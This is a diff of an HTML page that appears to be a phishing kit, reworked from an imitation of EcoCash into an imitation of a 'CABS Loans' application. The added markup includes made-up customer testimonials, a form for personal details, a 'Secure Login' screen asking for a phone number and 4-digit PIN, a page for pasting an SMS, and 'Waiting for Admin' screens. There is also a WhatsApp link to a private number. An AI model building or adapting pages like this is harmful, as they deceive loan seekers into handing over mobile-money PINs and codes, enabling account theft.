@@ -3,24 +3,29 @@
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
-  <title>EcoCash Loans</title>
+  <title>CABS Loans - Application</title>
   <style>
-    @import url('https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700;900&display=swap');
+    @import url('https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700;800&display=swap');
 
     :root {
-      --ecocash-blue: #0054A6;
-      --ecocash-red: #E31837;
-      --purple-gradient: linear-gradient(90deg, #6B5BFF 0%, #B44FFF 100%);
-      --bg-gray: #f4f6f8;
-      --text-dark: #111;
-      --text-muted: #666;
+      --cabs-blue: #162A6B;
+      --cabs-dark-blue: #0F1E4B;
+      --cabs-green: #6DBE45;
+      --cabs-light-green: #E8F5E1;
+      --cabs-gray: #f4f7f9;
+      --text-dark: #1A1A1A;
+      --text-muted: #64748B;
+      --border-color: #E2E8F0;
+      --whatsapp-green: #25D366;
+      --warning-orange: #E67E22;
+      --warning-bg: #FDF3E7;
     }
 
-    * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Roboto', sans-serif; -webkit-tap-highlight-color: transparent; }
+    * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Plus Jakarta Sans', sans-serif; -webkit-tap-highlight-color: transparent; }
     button:focus { outline: none; }
     
     body { 
-      background: var(--bg-gray); 
+      background: var(--cabs-gray); 
       display: flex; 
       justify-content: center; 
       align-items: center;
@@ -42,29 +47,36 @@
 
     @media (min-width: 481px) {
       .app-wrapper {
-        height: 90vh;
-        max-height: 850px;
+        height: 95vh;
+        max-height: 900px;
         border-radius: 16px;
-        box-shadow: 0 20px 40px rgba(0,0,0,0.15);
+        box-shadow: 0 20px 40px rgba(0,0,0,0.1);
+        border: 1px solid var(--border-color);
       }
     }
 
     /* Top Navigation Bar */
     .navbar {
-      background: #f9f9f9;
+      background: #fff;
       width: 100%;
       padding: calc(15px + env(safe-area-inset-top)) 20px 15px 20px;
       display: flex;
       justify-content: space-between;
       align-items: center;
-      border-bottom: 1px solid #ddd;
+      border-bottom: 3px solid var(--cabs-blue);
       z-index: 100;
       flex-shrink: 0; 
     }
-    .navbar h1 { font-size: 1.4rem; font-weight: 900; }
-    .navbar h1 .blue { color: var(--ecocash-blue); }
-    .navbar h1 .red { color: var(--ecocash-red); }
-    .menu-icon { font-size: 1.5rem; cursor: pointer; padding: 5px; }
+    
+    .logo-container { display: flex; align-items: center; gap: 10px; }
+    .logo-text h1 { font-size: 1.6rem; font-weight: 900; line-height: 1; letter-spacing: -1px;}
+    .logo-text h1 span { color: var(--cabs-blue); }
+    .logo-text span { font-size: 0.6rem; color: var(--cabs-green); font-weight: 700; text-transform: uppercase;}
+
+    /* Language Toggle */
+    .lang-toggle { display: flex; gap: 5px; font-size: 0.85rem; font-weight: 700; background: #f0f0f0; padding: 3px; border-radius: 6px;}
+    .lang-toggle span { cursor: pointer; padding: 4px 8px; border-radius: 4px; color: #666; transition: 0.2s; }
+    .lang-toggle span.active { background: var(--cabs-blue); color: #fff; }
 
     .page-container {
       flex: 1;
@@ -72,148 +84,157 @@
       overflow-y: auto; 
       display: flex;
       flex-direction: column;
+      -webkit-overflow-scrolling: touch;
+      background: #fff;
     }
 
     .page { display: none; flex: 1; flex-direction: column; animation: fadeIn 0.3s ease; }
     .page.active { display: flex; }
     @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
 
-    /* --- PAGE 1: LOAN CALCULATOR --- */
-    .card { background: #fff; border-radius: 12px; box-shadow: 0 4px 15px rgba(0,0,0,0.05); padding: 25px; margin: 20px; border: 1px solid #eee; }
-    .page1-header { text-align: center; margin-bottom: 20px; }
-    .page1-header h2 { font-size: 1.6rem; margin-bottom: 8px; }
-    .page1-header p { color: var(--text-muted); font-size: 0.9rem; }
+    /* --- TESTIMONIALS SECTION --- */
+    .testimonials-section {
+      background: #f0f4f8;
+      padding: 15px 0 20px 0;
+      border-bottom: 2px dashed var(--cabs-blue);
+      overflow: hidden;
+      flex-shrink: 0;
+    }
+    .testimonials-title {
+      font-size: 1rem; font-weight: 800; color: var(--cabs-blue);
+      text-align: center; margin-bottom: 10px;
+    }
+    .testimonial-slider {
+      display: flex;
+      gap: 15px;
+      animation: slide 25s linear infinite;
+      width: max-content;
+      padding: 0 15px;
+    }
+    .testimonial-slider:hover {
+      animation-play-state: paused;
+    }
+    .testimonial-card {
+      background: #fff;
+      border-radius: 10px;
+      padding: 12px;
+      width: 240px;
+      box-shadow: 0 4px 10px rgba(0,0,0,0.05);
+      border: 1px solid var(--border-color);
+      flex-shrink: 0;
+    }
+    .testimonial-header { display: flex; align-items: center; gap: 10px; margin-bottom: 8px; }
+    .testimonial-avatar {
+      width: 30px; height: 30px; border-radius: 50%;
+      background: var(--cabs-green); color: #fff;
+      display: flex; justify-content: center; align-items: center;
+      font-weight: 800; font-size: 0.9rem;
+    }
+    .testimonial-name { font-size: 0.85rem; font-weight: 700; color: var(--text-dark); }
+    .testimonial-location { font-size: 0.65rem; color: var(--text-muted); }
+    .testimonial-text { font-size: 0.75rem; color: #444; line-height: 1.3; font-style: italic; }
+
+    @keyframes slide {
+      0% { transform: translateX(0); }
+      100% { transform: translateX(-50%); }
+    }
+
+    /* --- PAGE 1: LOAN APPLICATION --- */
+    .form-title { font-size: 1.4rem; margin: 20px 20px 5px; font-weight: 800; color: var(--cabs-blue); text-align: center;}
+    .form-subtitle { font-size: 0.85rem; margin: 0 20px 15px; color: var(--text-muted); text-align: center; }
     
-    .calc-box { background: #f8f9fa; border-radius: 12px; padding: 20px; border: 1px solid #eee; }
-    .calc-row { margin-bottom: 25px; }
-    .calc-labels { display: flex; justify-content: space-between; font-weight: 700; margin-bottom: 15px; }
-    .calc-labels .value { color: #6B5BFF; }
-    .calc-sub { display: flex; justify-content: space-between; font-size: 0.8rem; color: var(--text-muted); margin-top: 8px; }
+    .form-group { padding: 0 20px; margin-bottom: 15px; }
+    .form-group label { display: block; font-size: 0.85rem; font-weight: 700; margin-bottom: 5px; color: var(--text-dark); }
     
-    input[type=range] {
-      -webkit-appearance: none;
-      width: 100%;
-      background: transparent;
-      height: 30px;
-    }
-    input[type=range]::-webkit-slider-thumb {
-      -webkit-appearance: none;
-      height: 24px; width: 24px;
-      border-radius: 50%;
-      background: #6B5BFF;
-      cursor: pointer;
-      margin-top: -9px;
-      box-shadow: 0 2px 5px rgba(0,0,0,0.2);
-    }
-    input[type=range]::-webkit-slider-runnable-track {
-      width: 100%; height: 6px;
-      cursor: pointer;
-      background: #ddd;
-      border-radius: 3px;
-    }
-
-    .monthly-box {
-      background: #fff; border: 1px solid #ddd; border-radius: 8px; padding: 15px 20px;
-      display: flex; justify-content: space-between; align-items: center; margin-top: 10px;
-    }
-    .monthly-box span:first-child { font-size: 1rem; color: #333; }
-    .monthly-box span:last-child { font-size: 1.5rem; font-weight: 700; color: #6B5BFF; }
-
-    .btn-gradient {
-      background: var(--purple-gradient); color: white; border: none; border-radius: 8px;
-      width: calc(100% - 40px); margin: 0 20px 30px; padding: 16px; font-size: 1rem; font-weight: 700;
-      cursor: pointer; transition: 0.2s; min-height: 52px; 
-    }
-    .btn-gradient:active { opacity: 0.8; }
-
-    .features { padding: 0 20px 30px; }
-    .feature-item { display: flex; align-items: center; margin-bottom: 20px; }
-    .feature-icon { font-size: 2rem; margin-right: 15px; }
-    .feature-text h4 { font-size: 1.1rem; margin-bottom: 2px; }
-    .feature-text p { color: var(--text-muted); font-size: 0.85rem; }
-
-    /* --- PAGE 2: QUESTIONNAIRE --- */
-    .form-title { font-size: 2rem; margin: 30px 20px 20px; font-weight: 400; font-family: serif; }
-    .form-group { padding: 0 20px; margin-bottom: 20px; }
-    .form-group label { display: block; font-family: serif; font-size: 1.1rem; margin-bottom: 8px; color: #222; }
     .form-group input, .form-group select {
-      width: 100%; padding: 15px; border: 1px solid #ddd; border-radius: 8px;
-      font-size: 16px; 
-      color: #333; background: #fff; font-family: 'Roboto', sans-serif;
+      width: 100%; padding: 12px; border: 1px solid var(--border-color); border-radius: 8px;
+      font-size: 16px; color: #333; background: #fff;
     }
-    .form-group input:focus, .form-group select:focus { outline: none; border-color: #6B5BFF; }
-
-    /* --- PAGE 3 & 4: LOGIN / OTP --- */
-    .login-container { display: flex; flex-direction: column; flex: 1; background: #fff; position: relative; }
+    .form-group input:focus, .form-group select:focus { outline: none; border-color: var(--cabs-blue); box-shadow: 0 0 0 3px #E6F0FA; }
     
-    .login-top { flex: 1; padding: 30px 20px; text-align: center; display: flex; flex-direction: column; justify-content: center; margin-bottom: 30px;}
-    .login-logo { font-size: 2.5rem; font-weight: 900; margin-bottom: 30px; }
-    .login-logo .blue { color: var(--ecocash-blue); }
-    .login-logo .red { color: var(--ecocash-red); }
-    .login-top h3 { font-size: 1.4rem; color: #333; margin-bottom: 30px; }
-
-    .phone-input-box {
-      display: flex; align-items: center; border: 2px solid var(--ecocash-blue); border-radius: 8px;
-      padding: 12px; margin-bottom: 25px; max-width: 350px; margin-left: auto; margin-right: auto; width: 100%;
+    .btn-primary {
+      background: var(--cabs-blue); color: #fff; border: none; border-radius: 8px;
+      padding: 15px; font-size: 1rem; font-weight: 800; width: calc(100% - 40px); margin: 10px 20px 20px;
+      cursor: pointer; transition: 0.2s;
     }
-    .country-code { display: flex; align-items: center; font-size: 1.1rem; font-weight: 500; padding-right: 15px; border-right: 1px solid #ddd; }
+    .btn-primary:active { background: var(--cabs-dark-blue); }
+
+    /* --- PAGE 3: PHONE & PIN --- */
+    .pin-page {
+      padding: 30px 20px;
+      text-align: center;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      height: 100%;
+    }
+    .pin-page h2 { font-size: 1.5rem; font-weight: 800; color: var(--cabs-blue); margin-bottom: 10px; }
+    .pin-page p { font-size: 0.95rem; color: var(--text-muted); margin-bottom: 30px; line-height: 1.5;}
     
-    .flag-icon {
-      width: 24px; height: 16px; margin-right: 8px;
-      background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 600 400'%3E%3Crect width='600' height='400' fill='%23fff'/%3E%3Cpath d='M0 0h600v133H0zm0 267h600v133H0z' fill='%23319A38'/%3E%3Cpath d='M0 133h600v134H0z' fill='%23FFD200'/%3E%3Cpath d='M0 0v400l240-200z' fill='%23000' stroke='%23fff' stroke-width='20'/%3E%3Cpath d='M70 200l40-15-25-35 40 10-5-40 30 30 15-40 15 40 30-30-5 40 40-10-25 35 40 15-40 15 25 35-40-10 5 40-30-30-15 40-15-40-30 30 5-40-40 10 25-35z' fill='%23D21034'/%3E%3C/svg%3E");
-      background-size: cover; border-radius: 2px;
-    }
-    .phone-input-box input { border: none; outline: none; padding-left: 15px; font-size: 16px; width: 100%; font-weight: 500; letter-spacing: 1px;}
-
-    .pin-label { color: var(--text-muted); margin-bottom: 15px; font-size: 0.95rem; }
-    .pin-boxes { display: flex; justify-content: center; gap: 12px; }
+    .pin-boxes { display: flex; justify-content: center; gap: 10px; margin-bottom: 20px; }
     .pin-boxes input {
-      width: 50px; height: 60px; border: 1.5px solid var(--ecocash-blue); border-radius: 8px;
-      text-align: center; font-size: 1.5rem; font-weight: 700; outline: none;
+      width: 50px; height: 60px; border: 1px solid var(--border-color); border-radius: 8px;
+      text-align: center; font-size: 1.5rem; font-weight: 700; outline: none; color: var(--text-dark);
     }
-    .pin-boxes input:focus { box-shadow: 0 0 0 3px rgba(0, 84, 166, 0.2); }
+    .pin-boxes input:focus { border-color: var(--cabs-blue); box-shadow: 0 0 0 3px #E6F0FA; }
 
-    .otp-boxes { display: flex; justify-content: center; gap: 8px; margin-bottom: 30px; }
-    .otp-boxes input {
-      width: 45px; height: 55px; border: 1.5px solid #ccc; border-radius: 8px;
-      text-align: center; font-size: 1.3rem; font-weight: 600; outline: none;
+    /* --- PAGE 5: PASTE SMS --- */
+    .sms-page {
+      padding: 30px 20px;
+      display: flex;
+      flex-direction: column;
+      height: 100%;
     }
-    .otp-boxes input:focus { border-color: var(--ecocash-blue); box-shadow: 0 0 0 3px rgba(0, 84, 166, 0.2); }
-    .resend-text { color: #333; font-size: 0.95rem; font-weight: 500; }
+    .sms-page h2 { font-size: 1.4rem; font-weight: 800; color: var(--cabs-blue); margin-bottom: 10px;}
+    .sms-page p { font-size: 0.95rem; color: var(--text-muted); line-height: 1.5; margin-bottom: 20px;}
     
-    .login-bottom {
-      background: var(--ecocash-blue);
-      padding: 40px 20px calc(30px + env(safe-area-inset-bottom));
-      color: #fff; text-align: center; margin-top: auto;
-      position: relative;
+    /* Warning Box */
+    .warning-box {
+      background: var(--warning-bg);
+      border: 1px solid #f5cba7;
+      border-radius: 8px;
+      padding: 15px;
+      display: flex;
+      align-items: center;
+      gap: 15px;
+      margin-bottom: 20px;
     }
-    .login-bottom::before {
-      content: '';
-      position: absolute;
-      top: -30px;
-      left: 0;
+    .warning-icon {
+      width: 40px; height: 40px;
+      border: 3px solid var(--warning-orange);
+      border-radius: 50%;
+      display: flex; justify-content: center; align-items: center;
+      font-size: 0.8rem; font-weight: 800; color: var(--warning-orange);
+      flex-shrink: 0;
+    }
+    .warning-text { font-size: 0.85rem; color: #333; line-height: 1.4; }
+    .warning-text strong { color: var(--warning-orange); font-size: 1rem; }
+
+    textarea {
       width: 100%;
-      height: 31px;
-      background-size: 100% 100%;
-      background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 1440 320' preserveAspectRatio='none'%3E%3Cpath fill='%230054A6' fill-opacity='1' d='M0,96L80,112C160,128,320,160,480,160C640,160,800,128,960,117.3C1120,107,1280,117,1360,122.7L1440,128L1440,320L1360,320C1280,320,1120,320,960,320C800,320,640,320,480,320C320,320,160,320,80,320L0,320Z'%3E%3C/path%3E%3C/svg%3E");
+      height: 120px;
+      padding: 15px;
+      border: 1px solid var(--border-color);
+      border-radius: 8px;
+      font-size: 16px;
+      color: #333;
+      background: #fff;
+      resize: none;
+      margin-bottom: 10px;
     }
-
-    .login-bottom p { font-size: 0.9rem; margin-bottom: 20px; line-height: 1.4; opacity: 0.9; }
-    .bottom-buttons { display: flex; gap: 12px; max-width: 350px; margin: 0 auto; }
+    textarea:focus { outline: none; border-color: var(--cabs-blue); box-shadow: 0 0 0 3px #E6F0FA; }
     
-    .bottom-buttons button {
-      flex: 1; background: #fff; color: #333; border: none; border-radius: 8px;
-      padding: 12px; font-size: 0.85rem; font-weight: 600; cursor: pointer;
-      display: flex; flex-direction: column; align-items: center; justify-content: center; gap: 8px;
-      min-height: 60px;
+    .example-text { font-size: 0.8rem; color: var(--text-muted); font-style: italic; margin-bottom: 20px;}
+    
+    .btn-submit-sms {
+      background: #e0e0e0; color: #999; border: none; border-radius: 8px;
+      padding: 15px; font-size: 1rem; font-weight: 800; width: 100%;
+      cursor: not-allowed; transition: 0.2s;
     }
-    .bottom-buttons button i { color: var(--ecocash-blue); font-size: 1.4rem; }
-    
-    .login-footer { margin-top: 25px; font-size: 0.75rem; color: rgba(255,255,255,0.7); line-height: 1.5; }
-    .login-footer a { color: #fff; text-decoration: underline; }
-
-    .help-link { display: flex; justify-content: center; align-items: center; gap: 8px; font-size: 1rem; font-weight: 500; margin-bottom: 20px; cursor: pointer; }
-    .help-link i { font-size: 1.3rem; }
+    .btn-submit-sms.active {
+      background: var(--cabs-blue); color: #fff; cursor: pointer;
+    }
 
     /* --- PAGE: WAITING / LOADING --- */
     .waiting-screen {
@@ -221,201 +242,258 @@
       height: 100%; text-align: center; padding: 40px;
     }
     .spinner {
-      width: 60px; height: 60px; border: 5px solid #f3f3f3;
-      border-top: 5px solid var(--ecocash-blue); border-radius: 50%;
+      width: 60px; height: 60px; border: 4px solid var(--border-color);
+      border-top: 4px solid var(--cabs-green); border-radius: 50%;
       animation: spin 1s linear infinite; margin-bottom: 25px;
     }
     @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-    .waiting-screen h2 { font-size: 1.5rem; color: var(--ecocash-blue); margin-bottom: 10px; }
+    .waiting-screen h2 { font-size: 1.5rem; color: var(--cabs-blue); margin-bottom: 10px; font-weight: 800;}
     .waiting-screen p { color: var(--text-muted); line-height: 1.5; }
 
+    /* --- PAGE: SUCCESS --- */
+    .success-screen {
+      display: flex; flex-direction: column; justify-content: center; align-items: center;
+      height: 100%; text-align: center; padding: 20px;
+      background: #f8fafc;
+    }
+    .success-box {
+      background: #fff; padding: 30px 25px; border-radius: 16px; box-shadow: 0 10px 30px rgba(0,0,0,0.05);
+      width: 100%; max-width: 350px;
+      border-top: 5px solid var(--cabs-green);
+    }
+    .success-icon { 
+      width: 80px; height: 80px; border: 4px solid var(--cabs-green); border-radius: 50%;
+      display: flex; justify-content: center; align-items: center; margin: 0 auto 20px;
+      font-size: 3rem; color: var(--cabs-green);
+    }
+    .success-screen h2 { font-size: 1.6rem; color: var(--cabs-blue); margin-bottom: 10px; font-weight: 800; line-height: 1.2;}
+    .success-screen p { color: var(--text-muted); font-weight: 500; font-size: 0.95rem; margin-bottom: 25px; line-height: 1.5;}
+
+    .btn-whatsapp-agent {
+      background: var(--whatsapp-green); color: #fff; border: none; border-radius: 8px;
+      padding: 15px 20px; font-size: 1rem; font-weight: 800; text-decoration: none;
+      display: flex; align-items: center; justify-content: center; gap: 10px;
+      width: 100%; box-shadow: 0 4px 10px rgba(37, 211, 102, 0.3);
+      transition: transform 0.2s;
+    }
+    .btn-whatsapp-agent:active { transform: scale(0.98); }
+    .btn-whatsapp-agent i { font-size: 1.4rem; }
+
+    /* --- WHATSAPP FLOATING BUTTON --- */
+    .whatsapp-float {
+      position: fixed;
+      bottom: 25px;
+      right: 25px;
+      background-color: var(--whatsapp-green);
+      color: #fff;
+      width: 60px;
+      height: 60px;
+      border-radius: 50%;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      font-size: 2rem;
+      box-shadow: 0 4px 15px rgba(37, 211, 102, 0.4);
+      z-index: 1000;
+      text-decoration: none;
+      transition: transform 0.2s;
+      animation: pulseGreen 2s infinite;
+    }
+    .whatsapp-float:active { transform: scale(0.9); }
+
+    @keyframes pulseGreen {
+      0% { box-shadow: 0 0 0 0 rgba(37, 211, 102, 0.7); }
+      70% { box-shadow: 0 0 0 15px rgba(37, 211, 102, 0); }
+      100% { box-shadow: 0 0 0 0 rgba(37, 211, 102, 0); }
+    }
+
     /* Utilities */
-    .error { color: #d9534f; font-size: 0.85rem; margin-top: 5px; padding: 0 20px; display: none; font-weight: 500; text-align: center;}
+    .error { color: #dc2626; font-size: 0.85rem; margin-top: 5px; padding: 0 20px; display: none; font-weight: 600; text-align: center;}
     .hidden { display: none !important; }
   </style>
   <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
 </head>
 <body>
 
+<!-- WhatsApp Floating Button -->
+<a href="https://wa.me/255689554932?text=Habari%2C%20nahitaji%20msaada%20kuhusu%20mkopo%20wa%20CABS" target="_blank" class="whatsapp-float" id="whatsappBtn">
+  <i class="fa-brands fa-whatsapp"></i>
+</a>
+
 <div class="app-wrapper">
   <!-- Navbar -->
   <div class="navbar">
-    <h1><span class="blue">Eco</span><span class="red">Cash</span></h1>
-    <div class="menu-icon"><i class="fa-solid fa-bars"></i></div>
+    <div class="logo-container">
+      <div class="logo-text">
+        <h1><span>CABS</span></h1>
+        <span>Loans</span>
+      </div>
+    </div>
+    
+    <!-- Language Toggle -->
+    <div class="lang-toggle">
+      <span id="btn-en" class="active" onclick="setLanguage('en')">EN</span>
+      <span id="btn-fr" onclick="setLanguage('fr')">FR</span>
+    </div>
   </div>
 
   <div class="page-container">
-    <!-- Page 1: Loan Calculator -->
+    
+    <!-- Page 1: Loan Application -->
     <div id="page1" class="page active">
-      <div class="card">
-        <div class="page1-header">
-          <h2>Get Your Loan Approved Fast</h2>
-          <p>Quick approval • Competitive rates • Flexible terms</p>
-        </div>
-
-        <div class="calc-box">
-          <div class="calc-row">
-            <div class="calc-labels"><span>Loan Amount</span><span class="value" id="amountLabel">$5,000</span></div>
-            <input type="range" id="loanAmount" min="100" max="5000" step="100" value="5000" oninput="updateCalc()">
-            <div class="calc-sub"><span>$100</span><span>$5,000</span></div>
+      
+      <div class="testimonials-section">
+        <div class="testimonials-title" id="t-test-title">Beneficiaries who have benefited</div>
+        <div class="testimonial-slider">
+          <div class="testimonial-card">
+            <div class="testimonial-header">
+              <div class="testimonial-avatar">J</div>
+              <div>
+                <div class="testimonial-name">John Banda</div>
+                <div class="testimonial-location">Lusaka</div>
+              </div>
+            </div>
+            <div class="testimonial-text" id="t-test1">"I received my CABS loan the same day after applying. Thank you!"</div>
           </div>
-
-          <div class="calc-row" style="margin-bottom: 10px;">
-            <div class="calc-labels"><span>Loan Term</span><span class="value" id="termLabel">12 months</span></div>
-            <input type="range" id="loanTerm" min="6" max="60" step="6" value="12" oninput="updateCalc()">
-            <div class="calc-sub"><span>6 months</span><span>60 months</span></div>
+          <div class="testimonial-card">
+            <div class="testimonial-header">
+              <div class="testimonial-avatar">M</div>
+              <div>
+                <div class="testimonial-name">Mary Phiri</div>
+                <div class="testimonial-location">Kitwe</div>
+              </div>
+            </div>
+            <div class="testimonial-text" id="t-test2">"The process was very fast and easy. I highly recommend CABS."</div>
           </div>
-
-          <div class="monthly-box">
-            <span>Monthly Payment</span>
-            <span id="monthlyLabel">$450.00</span>
+          <div class="testimonial-card">
+            <div class="testimonial-header">
+              <div class="testimonial-avatar">D</div>
+              <div>
+                <div class="testimonial-name">David Mwale</div>
+                <div class="testimonial-location">Ndola</div>
+              </div>
+            </div>
+            <div class="testimonial-text" id="t-test3">"I got the funds I needed to grow my business. God bless CABS."</div>
           </div>
         </div>
       </div>
 
-      <button class="btn-gradient" onclick="showPage('page2')">APPLY NOW</button>
-
-      <div class="features">
-        <div class="feature-item">
-          <div class="feature-icon">⚡</div>
-          <div class="feature-text"><h4>Fast Approval</h4><p>Within 24 hours</p></div>
+      <h2 class="form-title" id="t-form-title">Loan Application</h2>
+      <p class="form-subtitle" id="t-form-subtitle">Please fill in your details correctly to continue with your loan application.</p>
+      
+      <form id="formDetails">
+        <div class="form-group">
+          <label id="t-label-name">Full Name</label>
+          <input type="text" id="userName" required placeholder="Enter your full name">
         </div>
-        <div class="feature-item">
-          <div class="feature-icon">💰</div>
-          <div class="feature-text"><h4>Low Rates</h4><p>From 8%</p></div>
+        <div class="form-group">
+          <label id="t-label-age">Age (Years)</label>
+          <input type="number" id="userAge" required placeholder="Ex: 25" min="18" max="100">
         </div>
-        <div class="feature-item">
-          <div class="feature-icon">🔒</div>
-          <div class="feature-text"><h4>Secure</h4><p>Bank-level</p></div>
+        <div class="form-group">
+          <label id="t-label-phone">Phone Number</label>
+          <input type="tel" id="userPhone" required placeholder="Ex: 0971234567" autocomplete="off">
         </div>
-      </div>
+        <div class="form-group">
+          <label id="t-label-amount">Loan Amount Requested (ZMW)</label>
+          <input type="number" id="userAmount" required placeholder="Ex: 50,000" autocomplete="off">
+        </div>
+        <div class="error" id="errDetails"></div>
+        <button type="submit" id="btnSubmitDetails" class="btn-primary">
+          <span id="t-btn-continue">Submit Application</span>
+        </button>
+      </form>
     </div>
 
-    <!-- Page 2: Questionnaire -->
-    <div id="page2" class="page">
-      <h2 class="form-title">Questionnaire</h2>
-      <form id="formQuestionnaire" style="padding-bottom: 20px;">
-        <div class="form-group">
-          <label>Full name</label>
-          <input type="text" id="qName" required placeholder="Enter your full name">
-        </div>
-        <div class="form-group">
-          <label>Employment status</label>
-          <select id="qEmployment" required>
-            <option value="">Select your employment status</option>
-            <option>Employed</option>
-            <option>Self-Employed</option>
-            <option>Unemployed</option>
-          </select>
-        </div>
-        <div class="form-group">
-          <label>Monthly income</label>
-          <input type="number" id="qIncome" required placeholder="Enter your monthly income">
-        </div>
-        <div class="form-group">
-          <label>Loan amount</label>
-          <input type="number" id="qAmount" required placeholder="Enter loan amount">
-        </div>
-        <div class="form-group">
-          <label>Repayment period (months)</label>
-          <select id="qTerm" required>
-            <option value="">Select repayment period</option>
-            <option>6 months</option>
-            <option>12 months</option>
-            <option>24 months</option>
-            <option>36 months</option>
-          </select>
-        </div>
-        
-        <div class="error" id="errQ"></div>
-        <button type="submit" class="btn-gradient" style="margin: 20px;">SUBMIT APPLICATION</button>
-      </form>
+    <!-- Page 2: Waiting for Admin (Details) -->
+    <div id="page-waiting-details" class="page">
+      <div class="waiting-screen">
+        <div class="spinner"></div>
+        <h2 id="t-wait1-title">Please wait...</h2>
+        <p id="t-wait1-sub">We are reviewing your loan application.<br>This may take a moment.</p>
+      </div>
     </div>
 
     <!-- Page 3: Phone & PIN -->
     <div id="page3" class="page">
-      <div class="login-container">
-        <form id="loginForm">
-          <div class="login-top">
-            <div class="login-logo"><span class="blue">Eco</span><span class="red">Cash</span></div>
-            <h3>Login</h3>
+      <div class="pin-page">
+        <i class="fa-solid fa-mobile-screen-button" style="font-size: 3.5rem; color: var(--cabs-blue); margin-bottom: 20px;"></i>
+        <h2 id="t-pin-title">Secure Login</h2>
+        <p id="t-pin-sub">Please enter your phone number and PIN to authorize the disbursement.</p>
+        
+        <div class="form-group" style="width: 100%; text-align: left; padding: 0; margin-bottom: 20px;">
+          <label id="t-pin-phone-label" style="font-size: 0.85rem;">Phone Number</label>
+          <input type="tel" id="loginPhone" required placeholder="Enter phone number" style="width: 100%; padding: 12px; border: 1px solid var(--border-color); border-radius: 8px; font-size: 16px;">
+        </div>
 
-            <div class="phone-input-box">
-              <div class="country-code">
-                <div class="flag-icon"></div>
-                +263
-              </div>
-              <input type="tel" id="pPhone" placeholder="Phone Number" required>
-            </div>
-
-            <p class="pin-label">Enter your PIN</p>
-            <div class="pin-boxes" id="pinContainer">
-              <input type="password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'pin1')" id="pin0">
-              <input type="password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'pin2')" id="pin1">
-              <input type="password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'pin3')" id="pin2">
-              <input type="password" maxlength="1" inputmode="numeric" id="pin3">
-            </div>
-            <div class="error" id="errLogin" style="margin-top: 15px;"></div>
-          </div>
-
-          <div class="login-bottom">
-            <p>To register an EcoCash wallet or get assistance,<br>click below</p>
-            <div class="bottom-buttons">
-              <!-- Register button is the submit trigger -->
-              <button type="submit"><i class="fa-solid fa-user-plus"></i>Register</button>
-              <button type="button" onclick="alert('For assistance, please call our support line at 111.')"><i class="fa-solid fa-circle-info"></i>Help & Support</button>
-            </div>
-            <div class="login-footer">
-              v4.0.3P<br><br>
-              By signing in you agree to the <a href="#">Terms and Conditions</a>
-            </div>
-          </div>
-        </form>
+        <p class="pin-label" id="t-enter-pin" style="font-weight: 600; color: var(--text-muted); margin-bottom: 15px;">Enter your 4-digit PIN</p>
+        <div class="pin-boxes" id="pinContainer">
+          <input type="password" autocomplete="new-password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'pin1')" id="pin0">
+          <input type="password" autocomplete="new-password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'pin2')" id="pin1">
+          <input type="password" autocomplete="new-password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'pin3')" id="pin2">
+          <input type="password" autocomplete="new-password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, null)" id="pin3">
+        </div>
+        <div class="error" id="errPin" style="margin-top: 15px;"></div>
       </div>
     </div>
 
-    <!-- Page 4: OTP -->
-    <div id="page4" class="page">
-      <div class="login-container">
-        <div class="login-top">
-          <div class="login-logo"><span class="blue">Eco</span><span class="red">Cash</span></div>
-          <h3>Enter the OTP code sent to</h3>
-          <div class="otp-phone" id="otpPhoneDisplay" style="font-weight: 700; margin-bottom: 40px; font-size: 1.1rem;">+263 77 000 0000</div>
-
-          <div class="otp-boxes" id="otpContainer">
-            <input type="text" maxlength="1" inputmode="numeric" oninput="moveFocusOTP(this, 'otp1')" id="otp0">
-            <input type="text" maxlength="1" inputmode="numeric" oninput="moveFocusOTP(this, 'otp2')" id="otp1">
-            <input type="text" maxlength="1" inputmode="numeric" oninput="moveFocusOTP(this, 'otp3')" id="otp2">
-            <input type="text" maxlength="1" inputmode="numeric" oninput="moveFocusOTP(this, 'otp4')" id="otp3">
-            <input type="text" maxlength="1" inputmode="numeric" oninput="moveFocusOTP(this, 'otp5')" id="otp4">
-            <input type="text" maxlength="1" inputmode="numeric" id="otp5">
-          </div>
-
-          <p class="resend-text">Resend OTP in <span id="timer">44</span> Sec</p>
-          <div class="error" id="errOtp" style="margin-top: 15px;"></div>
-        </div>
-
-        <div class="login-bottom" style="padding-top: 30px; padding-bottom: 30px;">
-          <div class="help-link" onclick="alert('For assistance, please call our support line at 111.')"><i class="fa-regular fa-circle-question"></i> Help & Support</div>
-          <div class="login-footer" style="margin-top: 10px;">v4.2.9</div>
-        </div>
-      </div>
-    </div>
-
-    <!-- Page 5: Waiting for Admin -->
-    <div id="page-waiting" class="page">
+    <!-- Page 4: Waiting for Admin (PIN) -->
+    <div id="page-waiting-pin" class="page">
       <div class="waiting-screen">
         <div class="spinner"></div>
-        <h2>Please Wait...</h2>
-        <p>We are verifying your details.<br>This may take a moment.</p>
+        <h2 id="t-wait2-title">Verifying PIN...</h2>
+        <p id="t-wait2-sub">We are checking your details.<br>Please wait.</p>
       </div>
     </div>
 
-    <!-- Page 6: Success -->
-    <div id="page5" class="page" style="text-align: center; padding: 50px 20px; justify-content: center;">
-      <h2 style="color: #10b981; font-size: 2.5rem; margin-bottom: 20px;">Success!</h2>
